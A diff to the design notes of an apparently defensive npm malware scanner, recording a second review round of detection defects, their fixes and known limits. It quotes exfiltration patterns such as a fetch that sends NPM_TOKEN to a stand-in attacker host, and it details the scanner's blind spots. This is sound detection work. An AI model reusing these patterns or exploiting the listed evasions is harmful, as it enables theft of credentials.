@@ -3108,8 +3108,178 @@ Cost (each linear now; times on the VM):
 -8, -9, -10 and -23 can only add findings or inputs (-6: fewer "unchanged"); round1-20 and -21
 only remove; the cost items change no output on the tests.
 
+## Review round 2 of the fix loop (2026-12-24)
+
+A second review, of round 1's own changes, confirmed 23 defects. Each was reproduced at
+`2ae2ce7` (round 1) by an inert test in `tests/lang/test_round1_lang.py`,
+`tests/rules/test_round1_rules.py` or `tests/ecosystems/npm/test_round1_npm.py` (the
+`round2-N` comments). The benign twins pass both there and here. Versions:
+`EXTRACTOR_VERSION` 28, `FINGERPRINT_VERSION` 9, `GATES_VERSION` 11, `code.load-exfil` v4,
+`code.download-exec` v4, `code.agent-config-write` v4, `code.shipped-exe-run` v7,
+`npm.install-download` v18, `npm.canary-callback` v9 and `static.html-redirector` v6. The
+Stage 2 items are in [static.md](static.md#review-round-2-of-the-fix-loop-2026-12-24). See
+[decision 0038, addendum 2026-12-24 (round 2)](../decisions/0038-per-package-guards.md) and
+[decision 0035, addendum 2026-12-24 (round 2)](../decisions/0035-install-code-change-not-state.md).
+
+Recall (what round 1 quietly hid):
+
+- **Authorization objects are headers only by their uses (round2-1, `code.load-exfil` v4).**
+  Round 1's `_headers` decided by name first. An object with an `Authorization` key held in
+  `auth`, `authInfo`, `body.auth` or returned by `getAuth()` was a header before its uses were
+  read, so `axios.post(u, auth)` sent `NPM_TOKEN` in a body to an unrated host and nothing
+  counted it. Now only the object's places decide (`taint._place`, `_used_as`):
+  - A `headers:` key, a `headers` shorthand, a member named `headers`, `new Headers(...)`,
+    `setHeaders` or `Object.assign` into one of these is a header place.
+  - The object is a header only when at least one use is in a header place and none may be a
+    body.
+  - More than `MAX_HEADER_USES` uses read as a body (conservative).
+- **A wrapper kept in an object or on a member (round2-2, `code.download-exec` v4).** Round 1
+  followed a wrapper only through calls of its own name. `module.exports = { run }`,
+  `exports.run = run`, `o.go = (c) => execSync(c)`, a class field and a prototype method lost
+  their callers. `_Scopes.stored_as` now lists the properties a function is stored as, and
+  `run_commands` follows the method calls of those properties (`api.run(c)`).
+- **Options the rule can't read whole (round2-4, `code.load-exfil` v4).** `_redirecting`
+  summarised only an inline object literal. These were all read as the vendor's own options:
+  a `const` options object mutated later (`o.hostname = h`), merged (`Object.assign(o, x)`),
+  built by a call, held in a `let`, returned by a function, or keyed by a computed name. The
+  rule now reads the options' own keys:
+  - It summarises only an object literal, or a `const` bound to one whose name is mentioned
+    at most twice. A summary looks like `{ hostname: "x" }`.
+  - Anything else on an http-family call starts the `destination` as `UNKNOWN_OPTIONS`.
+    `load_exfil.host` then reads no host, so the cut doesn't apply.
+- **Page handlers handed on any way (round2-5, `static.html-redirector` v6).** In a page script,
+  `_Reach` used to follow only a function named as a call's argument or an `on*` assignment.
+  `send.bind(form)`, `const h = send`, `el["onsubmit"] = send`, `{ handleEvent: send }` and an
+  array callback hid the password form's `fetch`. In a page (`browser`), any mention of the
+  name that `_hands_on` reads as handing it on now reaches the function: a pair value, a
+  member assignment's right side, a declarator, a subscript, a `bind`.
+- **A loopback base URL must be the whole value (round2-6 and round2-22,
+  `code.agent-config-write` v4).** `LOOPBACK` checked only what followed the host. These were
+  all "on this machine": `"http://localhost" + ".c.attacker.example"`, `"http://127.0.0.1" +
+  suffix` and `"http://localhost:8080".replace("localhost", h)`. `agent_writes.loopback` now
+  reads the value after the literal. It may end the expression (`;`, `)`, `,`, a new line), or
+  add a path (`+ "/v1"`, a template whose host part ends at `/`). A port may be any
+  substitution (`` `:${p}` ``) or a number or name joined after the `:` (`":" + port`,
+  `String(port)`).
+- **Install data read by a built name (round2-7, fingerprint v9).** v8 joined only string
+  literals with `+`. `` `pay${x}.dat` ``, `["pay", "load.dat"].join("")`, `"pay".concat(...)`,
+  `"pay" + e + "load.dat"` and a name holding the path all read a swapped payload while gate 2
+  said "unchanged". `funnel._built_reads` now names every data file beside an install file
+  when one of these holds:
+  - The file reads or loads (`readFileSync`, `createReadStream`, `require`, `import`,
+    `copyFile`) a path built at run time from its own place (`__dirname`, `import.meta`).
+  - The file lists its own directory, or one a name holds, and reads any built path.
+- **A load by the package's own name (round2-8, `npm.install-download` v18).** During its own
+  install, a package's name resolves to the package itself. `require("kx/bin/spaces.js")` and
+  `require("kx")` (the `main`, `index.js` by default) were no load of the package's file, so
+  the export install code calls was never found and an uncalled export's `npx` was not
+  followed from there. `_Own.resolve` maps such a specifier to the file (through
+  `javascript.load_specifiers`). A module that loads itself by its own name reaches all its
+  exports.
+- **A name past the binding caps (round2-10, `npm.canary-callback` v9).** Past 16 values, an
+  identifier value was dropped without marking the name, so sixteen `d = z;` before `d = lib`
+  hid `d.get(u)`. Such a name now reads as any client (`_overflow`).
+- **A `bin` install configured through npm's environment (round2-11, `code.download-exec`
+  v4).** `GLOBAL_FLAG` also takes `npm_config_global=` (not `false`/`0`), `npm_config_prefix=`
+  and `npm_config_location=global` (any case), and `--prefix`/`-C` with any substitution
+  (`${os.homedir()}`, `$HOME`). `./vendor` and other relative prefixes stay project-local.
+- **ELF roles (round2-12, `code.shipped-exe-run` v7).** Round 1 believed the specification's
+  order (`PT_INTERP` before `PT_LOAD`) for a cut-off head. Linux reads every header, so a
+  crafted `addon.node` with `PT_INTERP` at index 9 was a library. A static PIE (`ET_DYN`, no
+  interpreter, an entry point) was a library even when read whole. The order is now believed
+  only with a shared library's zero `e_entry`. A cut-off head with an entry point can't tell
+  (the name is not believed). A whole file with an entry point and no interpreter is a
+  program.
+
+Noise (what round 1 added):
+
+- **`ExportReach` self-loads (round2-18, `npm.install-download` v18).** Round 1 reopened most
+  of K-3's cut. Any `import.meta`, any `__filename` and any `require`/`import` of a non-literal
+  made every export reached. That covered the ESM `__dirname` shim, `require(path.join(
+  __dirname, "../package.json"))`, `basename(__filename)` and `` require(`./locales/${l}.json`)
+  ``. `javascript._computed_load` now counts a load only in these cases:
+  - Its argument is a name that holds no constant (or is unbound).
+  - Its argument is built from `__filename` or `import.meta`.
+  - Its argument is built with no data-file suffix (`.json`, `.node`, `.css`, `.wasm` and the
+    like).
+- **A spread or an agent in the options (round2-19, `code.load-exfil` v4).** Round 1 turned
+  the own-vendor cut off for any `...` in the options text. That included a spread inside
+  nested `headers` and any `fetch` options, which can't name a host. Now:
+  - Only the options' own keys count.
+  - For `fetch`, only `agent`, `dispatcher` or a computed key counts.
+  - A plain keep-alive agent (`new https.Agent({ keepAlive: true })`, `undici`'s `Pool`, no
+    proxy, socks or tunnel in its name, no host options) is no redirect.
+- **Fingerprint listings (round2-20, fingerprint v9).** v8 named every data file beside any
+  install file whose bytes mentioned `readdir`, `opendir` or `glob`. That covered a `chmod`
+  loop over `bin/`, a bundle's unrelated helper and `require("glob")`. Their CSS and JSON
+  change every release, which brought back U9-6's volume. A listing now counts only together
+  with a built read (above). A listing of a fixed other directory doesn't count.
+- **Another object's member (round2-21, `code.download-exec` v4).** `_Scopes.handed_on`
+  matched the wrapper's name as any property. `argv.run` and `stats.run` handed on a
+  top-level `function run(c)`, so its parameter read every value of `c` file-wide. A
+  property mention now counts only for the function's own method name.
+- **Wrapped for export (round2-23, `static.html-redirector` v6).** A function given to
+  `memo`, `forwardRef`, `Object.freeze`, `observer`, `connect(...)`, `withRouter`, `inject`,
+  `defineComponent`, `markRaw` or `lazy` (`_WRAPPERS`) is not run by that call. In a page,
+  neither is one given to an imported function whose result is exported (`export default
+  withAuth(View)`). A local wrapper that calls its argument still runs it.
+
+Cost (times and peaks on the VM):
+
+- `_Bindings.bind` (round2-13): past a name's first eight values, a value is tested cheaply.
+  It counts if it is a network module's short text, or if a client word found once per file
+  falls inside it (`_Clients.within`). It is no longer read with `reading()`, which decoded up
+  to 4 KB and ran two regexes per value. A 200 KB `d=d=...` chain went from 18.6 s to 0.43 s.
+  The test bounds a nested chain that took 9 s at `2ae2ce7` to under 4 s.
+- Payload walks (round2-14) keep the walks of held values as segments, not copies of their
+  offsets and literals. `literals()` is a lazy generator over them. 4,000 `const aN=[B];
+  eval(aN)` over a 4,100-literal `B` peaked at 779 MB. The test bounds the peak to under
+  60 MB.
+- Where a function's name is handed on (round2-15): `_Reach._handed_to` no longer
+  materialises a query match for every argument of every call (`f(a,a,...)` with 1 M
+  arguments: +670 MB). `_Scopes._named_handed_on` no longer walks the tree per name. Both read
+  the name's mentions through `at_load._Mentions`, a memoised text search per name that
+  resolves only the identifiers it finds. It is capped at `MAX_MENTIONS` (20,000) mentions per
+  name and 8 GiB of search work per file. Past either cap, the name reads as handed on, so its
+  function runs (conservative). The same 300 K-argument file now peaks at 144 MB, against
+  143 MB with no function to find.
+- The command start (`_PREFIX`; round2-9 and round2-16, `npm.install-download` v18): round 1
+  bounded the prefix, so a command after a 1,025-character assignment value, nine assignments
+  or 17 flags was not read. The bounds are gone. No prefix part now runs over a character a
+  command may start at (`(`, `$(`, a quote), and parts are separated by spaces or tabs. Each
+  of the six patterns is linear. `(A=` x 400,000 (1.2 MB) went from 13.8 s for the six to
+  0.75 s; `(A=$(` and `"A=` repeated to 1 MB or more take under 1 s. `env -u X` takes its argument.
+
+Found while fixing round2-15 (pre-existing since F3, `87f2267`): `taint.word_index` and
+`at_load._Clients` searched `root.text` and used its offsets as the file's. A tree's root
+starts at its first token, so in a file that begins with blank lines or a comment, every
+word's offset was off by that many bytes. Flows and client spans were then lost (a file that
+starts with two new lines had no exfil flow). Both now add `root.start_byte`.
+
+**Not measured** on live data or a replay (the fix loop runs none). round2-1, -2, -4, -5, -6,
+-7, -8, -10, -11, -12 and -22 can only add findings or inputs. round2-18, -19, -20, -21 and
+-23 only remove them. The cost items change no output on the tests; past `_Mentions`' caps
+they add.
+
 ## Known limits
 
+- Review round 2 (2026-12-24):
+  - Fingerprint v9 doesn't name a data file read from a fixed other directory that the code
+    lists (`readdirSync(path.join(__dirname, ".."))`). It also misses a path built from a
+    name that doesn't start at the install file's own place (`readFileSync(process.argv[2])`).
+  - A function handed to any call still runs when that call does, including a CLI's
+    `.action(run)` and `axios.interceptors.request.use(send)`. Such a handler reads as run at
+    load (conservative, as an inline handler did before).
+  - A file with more than 20,000 mentions of one name, or more than 8 GiB of mention search
+    work (a crafted 60 K-function file), reads every function whose mentions are past the
+    caps as handed on. Their calls count as run at load.
+  - `_WRAPPERS` is a fixed list. A local higher-order component that isn't exported is
+    counted as running its argument.
+  - A shared library with a nonzero entry point and no interpreter now reads as a program,
+    so its library name is not believed (conservative).
+  - `load_exfil` reads a `const` options object only when its name is mentioned at most
+    twice. A third mention (a log line) makes the options unknown, which is noise and never a
+    cut.
 - Review round 1 (2026-12-24): a secret sent as an authorization header to a host Stage 2
   doesn't rate (`fetch("https://c.attacker.example", { headers: { Authorization: NPM_TOKEN }
   })`) is not counted: it reads as a client calling its API, and an owner-vendor or
